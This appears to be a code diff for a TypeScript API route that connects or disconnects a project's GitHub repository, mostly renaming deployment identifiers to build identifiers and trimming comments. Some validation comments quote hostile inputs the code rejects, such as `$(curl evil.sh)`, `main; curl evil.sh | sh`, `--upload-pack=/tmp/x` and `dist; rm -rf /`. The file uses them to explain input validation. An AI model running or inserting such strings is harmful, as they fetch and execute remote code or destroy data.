@@ -1,10 +1,9 @@
 /**
- * Connect/disconnect a project's GitHub repo (Phase 3c-1 Task 4):
+ * Connect/disconnect a project's GitHub repo:
  * `PUT`/`DELETE /projects/:id/repo`. Both routes MUTATE, so both are gated
- * by `requireProjectManage` (never `requireProjectRead` — see the phase
- * plan's non-negotiable rule 1, which names the exact Phase 3b-2 Critical
- * this guards against: nine mutating routes sat behind a read gate, letting
- * a leaked read-scoped token grant permanent project authority).
+ * by `requireProjectManage` (never `requireProjectRead`: a mutating route
+ * behind a read gate would let a leaked read-scoped token grant permanent
+ * project authority).
  * `requireProjectManage` also gives us, for free: byte-identical 404 for "no
  * such project" vs "exists but unreadable", 401 for an unrecognized bearer,
  * and 403 for a read-scoped PAT or a caller whose instance role does not
@@ -23,7 +22,7 @@ import type { ProjectRepoConfig } from "../shared/storage/types"
 import { sameRepo } from "../builds"
 
 /** What connecting a repo says about the build it asked for. */
-type FirstBuildResult = { deploymentId: string } | { waiting: true } | { error: string }
+type FirstBuildResult = { buildId: string } | { waiting: true } | { error: string }
 
 /**
  * Builds the main branch as soon as it is chosen, so connecting a repo is all
@@ -53,8 +52,8 @@ async function buildMainBranch(
   })
   // Asked first: what runs on this branch can still be a build of the repo from before.
   if (outcome === "waiting") return { waiting: true }
-  const deploymentId = buildQueue.activeDeploymentFor(projectId, branch)
-  return deploymentId === undefined ? { error: "Could not start the build" } : { deploymentId }
+  const buildId = buildQueue.activeBuildFor(projectId, branch)
+  return buildId === undefined ? { error: "Could not start the build" } : { buildId }
 }
 
 /**
@@ -88,7 +87,7 @@ function validateShortString(v: unknown, field: string): string | null {
 }
 
 /**
- * `branch` is destined for a `git clone --branch` / checkout in Phase 3c-2.
+ * `branch` is destined for a `git clone --branch` / checkout.
  * `validateShortString` alone accepted `main; curl evil.sh | sh` and, worse,
  * `--upload-pack=/tmp/x` — argument injection that turns a clone into
  * arbitrary local execution even with an argv array and no shell. Git's own
@@ -131,10 +130,10 @@ function validateCommand(v: unknown, field: string): string | null {
 function isSafeRepoRelativePath(v: string): boolean {
   if (v.length === 0 || v.length > MAX_PATH_CHARS) return false
   // Charset allowlist FIRST. The traversal rules below are about escaping
-  // the checkout root; this is about what 3c-2 may interpolate. `dist; rm
+  // the checkout root; this is about what a build may interpolate. `dist; rm
   // -rf /` and `$(curl evil.sh)` both satisfy every traversal rule — no
   // leading slash, no drive letter, no `..` segment — so without this they
-  // are accepted and become a shell-injection primitive the moment 3c-2
+  // are accepted and become a shell-injection primitive the moment a build
   // interpolates the value. Closing it at the point of record costs one
   // regex; leaving it open costs an injection audit at every future call
   // site, forever.
@@ -142,8 +141,8 @@ function isSafeRepoRelativePath(v: string): boolean {
   if (v.startsWith("/") || v.startsWith("\\")) return false
   if (/^[A-Za-z]:/.test(v)) return false
   const segments = v.split(/[\\/]+/)
-  // A bare `.` (or `./`) resolves to the checkout root itself, which in
-  // 3c-2 would serve the ENTIRE repo over HTTP — `.git`, a committed
+  // A bare `.` (or `./`) resolves to the checkout root itself, which
+  // would serve the ENTIRE repo over HTTP — `.git`, a committed
   // `.env`, everything. Serving the whole repo should be a deliberate act,
   // not the accidental result of an empty-ish default.
   if (segments.every((seg) => seg === "." || seg === "")) return false
@@ -151,10 +150,9 @@ function isSafeRepoRelativePath(v: string): boolean {
 }
 
 /**
- * `outputDir` is stored now but not read until Phase 3c-2, which joins it
+ * `outputDir` is stored here and read later by the build, which joins it
  * against the repo's checkout root to locate build output on disk. A
- * traversal accepted HERE becomes an arbitrary-file-read THERE — the exact
- * failure mode named in the phase plan's non-negotiable rule 5. Rejecting
+ * traversal accepted HERE becomes an arbitrary-file-read THERE. Rejecting
  * outright (not sanitizing) means a malicious value never gets a chance to
  * be silently rewritten into something that still escapes the root in a
  * way that's harder to reason about later.
@@ -168,7 +166,7 @@ function validateOutputDir(v: unknown): string | null {
   // check rejects) that previously satisfied every rule.
   //
   // Empty is allowed and means the build finds the folder itself
-  // (`build/frameworks/site-folder.ts`). `.` is still refused: it NAMES the
+  // (`builds/frameworks/site-folder.ts`). `.` is still refused: it NAMES the
   // repository root, and the search never answers with that.
   if (typeof v !== "string" || (v.trim() !== "" && !isSafeRepoRelativePath(v.trim()))) {
     return "outputDir must be empty, or a repo-relative path: no leading '/' or '\\', no drive letter, and no '..' segment"
@@ -181,8 +179,8 @@ export function createProjectRepoHandlers(deps: AppDeps) {
     // Security gate FIRST, unconditionally — before this route says
     // anything about whether the GitHub App is even configured. A caller
     // who isn't the project's owner/admin must get the exact same 403/404
-    // an owner would get on a fully-configured deployment; "not
-    // configured" is a deployment-level fact that must never leak to
+    // an owner would get on a fully-configured server; "not
+    // configured" is a build-level fact that must never leak to
     // someone who hasn't cleared authorization yet.
     const project = await requireProjectManage(deps, req, res, String(req.params.id), "connect a repository")
     if (!project) return
@@ -193,7 +191,7 @@ export function createProjectRepoHandlers(deps: AppDeps) {
     // clients mid-request.
     const appClient = deps.github.appClient
     if (!appClient) {
-      res.status(400).json({ error: "GitHub App is not configured on this deployment" })
+      res.status(400).json({ error: "GitHub App is not configured on this server" })
       return
     }
 
@@ -213,7 +211,7 @@ export function createProjectRepoHandlers(deps: AppDeps) {
       return
     }
 
-    // Non-negotiable rule 4: `installationId` (and `owner`/`name`) from the
+    // `installationId` (and `owner`/`name`) from the
     // client are NOT an authorization boundary just because they
     // type-checked above. Verify server-side, in order:
     //   1. the installation is one THIS CALLER can see — a forged id that
@@ -226,9 +224,8 @@ export function createProjectRepoHandlers(deps: AppDeps) {
     // response, never echoed back from the request body (see the `config`
     // construction below).
     //
-    // Step 1 checked the APP's installation list until Phase 3c-1b, which
-    // proves only that the App has the installation — never that the caller
-    // does. `callerCanSeeInstallation` closes that: the caller's set is
+    // The APP's installation list proves only that the App has the
+    // installation — never that the caller does. `callerCanSeeInstallation` closes that: the caller's set is
     // captured from `GET /user/installations` at sign-in and stored
     // server-side, and this route reads it rather than trusting the body.
     //
@@ -249,7 +246,7 @@ export function createProjectRepoHandlers(deps: AppDeps) {
     const githubDeps = { storage: deps.storage, githubApp: appClient }
     // The admin bearer with no session attached has no user, so it has no
     // installation set to filter against. It is allowed through: the admin
-    // token is a deployment-level operator credential held by whoever also
+    // token is a build-level operator credential held by whoever also
     // holds the App private key in the same environment, so gating it here
     // would restrict nothing an operator cannot already do directly. Every
     // OTHER caller — including an admin bearer that DOES carry a session, and
@@ -267,16 +264,16 @@ export function createProjectRepoHandlers(deps: AppDeps) {
     }
 
     // Step 2 is MEMBERSHIP in the installation's repo list, not a per-repo
-    // fetch. `getRepo(owner, name)` (removed in 3c-1b) was not proof of
+    // fetch. `getRepo(owner, name)` would not be proof of
     // anything: GitHub grants authenticated read of PUBLIC repo metadata
-    // regardless of installation, so any public repo on github.com passed
+    // regardless of installation, so any public repo on github.com would pass
     // it, and an unreachable PRIVATE repo answers 403 rather than 404 —
-    // which fell through `getRepo`'s `null`-on-404 contract into a thrown
+    // which would fall through a `null`-on-404 contract into a thrown
     // error and a 500, where a clean 400 belongs. Comparison is
     // case-insensitive because GitHub owner/repo names are, and the
     // canonical casing from the list is what gets stored.
     //
-    // Step 3 (security audit B4) is the check step 2 was mistaken for: is
+    // Step 3 is the check step 2 was mistaken for: is
     // this repo one THE CALLER can reach? The installation's list is
     // provably caller-independent — `listInstallationRepos` mints an
     // INSTALLATION token — so on an org that installed the App on "All
@@ -287,7 +284,8 @@ export function createProjectRepoHandlers(deps: AppDeps) {
     //
     // The refusal stays the SAME 400 as a genuine miss, deliberately: a
     // distinct "exists, but you can't see it" would be an existence oracle
-    // for private repo names — the exact leak Phase 3c-1b closed one level up.
+    // for private repo names — the same leak the installation check closes one
+    // level up.
     //
     // A 404 here is the caller's id being wrong, not a server fault. The
     // caller's installation set was captured at SIGN-IN, so it can name an
@@ -310,7 +308,7 @@ export function createProjectRepoHandlers(deps: AppDeps) {
     }
     // Same admin-bearer carve-out as step 1, for the same reason: a bare
     // admin bearer asserts no identity, so it has no per-user repo set to
-    // intersect with, and it is a deployment-level operator credential held
+    // intersect with, and it is a build-level operator credential held
     // by whoever also holds the App private key.
     const repos = ctx.user
       ? await filterReposForCaller(githubDeps, ctx.user, installationId as number, installationRepos)
@@ -347,16 +345,16 @@ export function createProjectRepoHandlers(deps: AppDeps) {
       const newMain = connecting || project.repoConfig?.branch !== config.branch
       let updated = await deps.storage.setProjectRepoConfig(project.id, config)
       if (connecting) {
-        await deps.workingVersions.repoChanged(project.id)
+        await deps.drafts.repoChanged(project.id)
         await forgetBranches(deps, project.id)
       }
       // Another branch of the same repo may have been built already.
       const known = newMain
-        ? (await deps.storage.listProjectBranches(project.id)).find((b) => b.branch === config.branch)?.activeDeploymentId
+        ? (await deps.storage.listProjectBranches(project.id)).find((b) => b.branch === config.branch)?.activeBuildId
         : undefined
       if (known) {
-        await deps.storage.activateDeployment(project.id, known)
-        updated = { ...updated, activeDeploymentId: known }
+        await deps.storage.activateBuild(project.id, known)
+        updated = { ...updated, activeBuildId: known }
       }
 
       // C3 -- adopt the identity the repo already carries, at CONNECT time
@@ -405,7 +403,7 @@ export function createProjectRepoHandlers(deps: AppDeps) {
           : undefined
       if (connecting) {
         // Notes which branches the repo already has, so that only a later push builds them.
-        void deps.workingVersions
+        void deps.drafts
           .refresh(project2, true)
           .catch((error: unknown) => console.error("[viewer] could not fetch from GitHub:", error))
       }
@@ -436,11 +434,11 @@ export function createProjectRepoHandlers(deps: AppDeps) {
 
     try {
       // `clearProjectRepoConfig` only touches the repo-config row — see its
-      // doc comment in storage/types.ts ("Must not touch deployments or
-      // `activeDeploymentId`") — so nothing else needs to be done here to
+      // doc comment in storage/types.ts ("Must not touch builds or
+      // `activeBuildId`") — so nothing else needs to be done here to
       // uphold that.
       await deps.storage.clearProjectRepoConfig(project.id)
-      await deps.workingVersions.repoChanged(project.id)
+      await deps.drafts.repoChanged(project.id)
     } catch (error) {
       if (error instanceof NotFoundError) {
         res.status(404).json({ error: error.message })
